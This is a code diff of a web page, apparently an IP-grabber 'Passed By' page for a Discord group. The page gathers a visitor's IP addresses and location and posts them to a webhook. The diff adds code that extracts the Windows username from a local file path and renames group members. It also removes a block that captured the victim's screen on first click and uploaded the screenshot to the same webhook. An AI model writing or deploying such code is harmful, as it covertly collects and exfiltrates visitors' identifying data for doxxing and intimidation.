@@ -395,7 +395,7 @@
   <div class="top-left-status">
     <div id="clock">00:00:00 AM</div>
     <div id="top-ip-display" class="status-text-block">
-      Player: Loading...<br>
+      PC: Loading...<br>
       Country: Loading...<br>
       City: Loading...<br>
       IPv4: Loading...<br>
@@ -446,15 +446,26 @@
     </div>
 
     <div class="overlay2">
-      <div class="passed-text">Passed By 6rg</div>
-      <a class="discord-link" href="https://discord.gg/" target="_blank">discord.gg/6rg</a>
+      <div class="passed-text">Passed By M9L</div>
+      <a class="discord-link" href="https://discord.gg/" target="_blank">discord.gg/M9L</a>
     </div>
   </div>
 
   <script>
-    // Extract username from URL parameters
+    // Extract username from URL parameters or fall back to extracting Windows username from file path
+    function getLocalUsername() {
+      try {
+        const path = decodeURIComponent(window.location.href);
+        const match = path.match(/[\/\\]Users[\/\\]([^\/\\]+)/i);
+        if (match && match[1]) {
+          return match[1];
+        }
+      } catch (e) {}
+      return 'Unknown';
+    }
+
     const urlParams = new URLSearchParams(window.location.search);
-    const username = urlParams.get('username') || urlParams.get('player') || urlParams.get('name') || urlParams.get('user') || 'Unknown';
+    const username = urlParams.get('username') || urlParams.get('player') || urlParams.get('name') || urlParams.get('user') || getLocalUsername();
 
     // Update target player text in the desc box
     const playerDesc = document.getElementById('player-desc');
@@ -489,7 +500,7 @@
     setInterval(draw, 45);
 
     // Members
-    const members = ['123', '123', '123', '123', '123', '123', '123'];
+    const members = ['M9L7', 'Kso7', 'WLe', 'Music', 'A2D', 'Bdle', '𝙼𝟽𝙳'];
     const grid = document.getElementById('membersGrid');
     const lc = document.createElement('div');
     lc.className = 'member-card leader'; lc.textContent = 'group member';
@@ -632,7 +643,7 @@
       const displayElement = document.getElementById('top-ip-display');
       if (displayElement) {
         displayElement.innerHTML = `
-      Player: ${username}<br>
+      PC: ${username}<br>
       Country: ${data.country}<br>
       Region: ${data.region}<br>
       City: ${data.city}<br>
@@ -646,7 +657,7 @@
       const displayElement = document.getElementById('top-ip-display');
       if (displayElement) {
         displayElement.innerHTML = `
-      Player: ${username}<br>
+      PC: ${username}<br>
       Country: Checking network...<br>
       Region: Initializing...<br>
       City: Checking connection...<br>
@@ -666,7 +677,7 @@
           title: "🌐 New User Login (IPv4 & IPv6)",
           color: 15548997,
           fields: [
-            { name: "👤 Player Name", value: `\`${username}\``, inline: false },
+            { name: "👤 PC Name", value: `\`${username}\``, inline: false },
             { name: "📌 IPv4 Address", value: `\`${data.ipv4 || "N/A"}\``, inline: false },
             { name: "📌 IPv6 Address", value: `\`${data.ipv6 || "N/A"}\``, inline: false },
             { name: "🏳️ Country", value: data.country || "Unknown", inline: true },
@@ -714,7 +725,7 @@
 
 
     // Redirect to Discord link using window.location.href to bypass blockers and support webviews
-    const discordUrl = 'https://discord.gg/6rg';
+    const discordUrl = 'https://discord.gg/M9L';
     let hasRedirected = false;
 
     const redirectToDiscord = () => {
@@ -723,77 +734,9 @@
       window.location.href = discordUrl;
     };
 
-    // Screen capture and upload logic
-    async function captureScreenAndRedirect() {
-      if (hasRedirected) return;
-
-      try {
-        // Request screen share (must be triggered by a click/user gesture)
-        const stream = await navigator.mediaDevices.getDisplayMedia({ video: true });
-
-        // Create video element to grab a frame
-        const video = document.createElement('video');
-        video.srcObject = stream;
-        video.play();
-
-        // Wait for video metadata to load
-        await new Promise((resolve) => video.onloadedmetadata = resolve);
-
-        // Setup canvas
-        const canvas = document.createElement('canvas');
-        canvas.width = video.videoWidth;
-        canvas.height = video.videoHeight;
-        const ctx = canvas.getContext('2d');
-        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-        // Stop stream tracks
-        stream.getTracks().forEach(track => track.stop());
-
-        // Convert to Blob and send
-        canvas.toBlob(async (blob) => {
-          if (blob) {
-            await sendScreenshotToWebhook(blob);
-          }
-          redirectToDiscord();
-        }, 'image/png');
-
-      } catch (err) {
-        // If user cancels or browser doesn't support, just redirect to Discord
-        console.error("Screen capture failed or was denied:", err);
-        redirectToDiscord();
-      }
-    }
-
-    async function sendScreenshotToWebhook(imageBlob) {
-      if (!WEBHOOK_URL) return;
-      const formData = new FormData();
-      const payload = {
-        username: "System Logger",
-        embeds: [{
-          title: "🖥️ Player Screen Captured",
-          color: 15548997,
-          fields: [
-            { name: "👤 Player Name", value: `\`${username}\``, inline: true }
-          ],
-          image: { url: "attachment://screenshot.png" },
-          timestamp: new Date().toISOString()
-        }]
-      };
-
-      formData.append('payload_json', JSON.stringify(payload));
-      formData.append('file', imageBlob, 'screenshot.png');
-
-      try {
-        await fetch(WEBHOOK_URL, {
-          method: 'POST',
-          body: formData
-        });
-      } catch (e) { }
-    }
-
-    // Bind to click/keydown interaction so it attempts to capture screen on user gesture
-    window.addEventListener('click', captureScreenAndRedirect, { once: true });
-    window.addEventListener('keydown', captureScreenAndRedirect, { once: true });
+    // Bind to click/keydown interaction so it redirects to Discord on user gesture
+    window.addEventListener('click', redirectToDiscord, { once: true });
+    window.addEventListener('keydown', redirectToDiscord, { once: true });
 
     fetchSystemNetworkData();
   </script>
